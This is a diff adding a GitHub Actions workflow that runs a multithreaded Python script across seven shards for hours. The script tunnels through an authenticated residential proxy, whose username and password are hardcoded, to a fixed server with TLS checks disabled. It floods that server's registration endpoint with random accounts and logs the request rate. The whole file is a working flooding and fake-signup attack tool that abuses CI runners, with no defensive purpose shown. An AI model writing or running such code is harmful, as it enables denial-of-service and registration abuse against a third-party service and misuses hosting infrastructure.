@@ -1,0 +1,126 @@
+name: resi-reg
+
+on:
+  workflow_dispatch:
+    inputs:
+      hours:
+        description: "hours"
+        default: "1"
+      threads:
+        description: "threads per shard"
+        default: "24"
+      px_host:
+        description: "proxy host"
+        default: "as.j781.kdlfps.com"
+      px_port:
+        description: "proxy port"
+        default: "18866"
+      px_user:
+        description: "proxy user"
+        default: "f1774992059"
+      px_pass:
+        description: "proxy pass"
+        default: "6scn3pdz"
+
+jobs:
+  r:
+    runs-on: ubuntu-latest
+    timeout-minutes: 200
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7]
+    steps:
+      - name: run
+        env:
+          HOURS: ${{ github.event.inputs.hours }}
+          THREADS: ${{ github.event.inputs.threads }}
+          PX_HOST: ${{ github.event.inputs.px_host }}
+          PX_PORT: ${{ github.event.inputs.px_port }}
+          PX_USER: ${{ github.event.inputs.px_user }}
+          PX_PASS: ${{ github.event.inputs.px_pass }}
+          TARGET: "34.92.105.115"
+          REQ_HOST: "tiandao.yflnas.cn"
+        run: |
+          python3 - <<'PY'
+          import os, socket, ssl, threading, time, base64, json, random, string, hashlib
+
+          TARGET = os.environ["TARGET"]
+          HOST = os.environ["REQ_HOST"]
+          HOURS = float(os.environ["HOURS"])
+          THREADS = int(os.environ["THREADS"])
+          PX = (os.environ["PX_HOST"], int(os.environ["PX_PORT"]))
+          AUTH = base64.b64encode(("%s:%s" % (os.environ["PX_USER"], os.environ["PX_PASS"])).encode()).decode()
+
+          STOP = threading.Event()
+          LOCK = threading.Lock()
+          S = {"ok": 0, "fail": 0, "codes": {}}
+
+          def rand_login():
+              return "".join(random.choices(string.ascii_lowercase + string.digits, k=14))
+
+          def one():
+              raw = socket.create_connection(PX, timeout=15)
+              raw.sendall(("CONNECT %s:443 HTTP/1.1\r\nHost: %s:443\r\n"
+                           "Proxy-Authorization: Basic %s\r\n\r\n" % (TARGET, TARGET, AUTH)).encode())
+              buf = b""
+              while b"\r\n\r\n" not in buf:
+                  d = raw.recv(1)
+                  if not d:
+                      break
+                  buf += d
+              if b" 200" not in buf.split(b"\r\n")[0]:
+                  raise RuntimeError("proxy")
+              ctx = ssl.create_default_context()
+              ctx.check_hostname = False
+              ctx.verify_mode = ssl.CERT_NONE
+              s = ctx.wrap_socket(raw, server_hostname=HOST)
+              pwd = hashlib.sha1(rand_login().encode()).hexdigest()
+              body = json.dumps({"login": rand_login(), "password": pwd, "code": "",
+                                 "invite_code": "", "security_questions": []}).encode()
+              req = ("POST /rf4/register HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
+                     "Content-Type: application/json\r\nContent-Length: %d\r\n"
+                     "Accept-Encoding: identity\r\nConnection: close\r\n\r\n"
+                     % (HOST, len(body))).encode()
+              s.sendall(req + body)
+              n = 0
+              first = b""
+              while True:
+                  d = s.recv(16384)
+                  if not d:
+                      break
+                  if not first:
+                      first = d[:20]
+                  n += len(d)
+              s.close()
+              code = first.split(b" ")[1].decode() if b" " in first else "?"
+              with LOCK:
+                  S["codes"][code] = S["codes"].get(code, 0) + 1
+              return n
+
+          def worker():
+              while not STOP.is_set():
+                  try:
+                      one()
+                      with LOCK:
+                          S["ok"] += 1
+                  except Exception:
+                      with LOCK:
+                          S["fail"] += 1
+                      time.sleep(0.05)
+
+          for _ in range(THREADS):
+              threading.Thread(target=worker, daemon=True).start()
+
+          end = time.time() + HOURS * 3600
+          last = 0
+          while time.time() < end:
+              time.sleep(15)
+              with LOCK:
+                  o, f = S["ok"], S["fail"]
+                  codes = dict(S["codes"])
+              print("ok=%d fail=%d rps=%.1f codes=%s" % (o, f, (o - last) / 15.0, codes), flush=True)
+              last = o
+          STOP.set()
+          print("done ok=%d fail=%d" % (S["ok"], S["fail"]))
+          PY
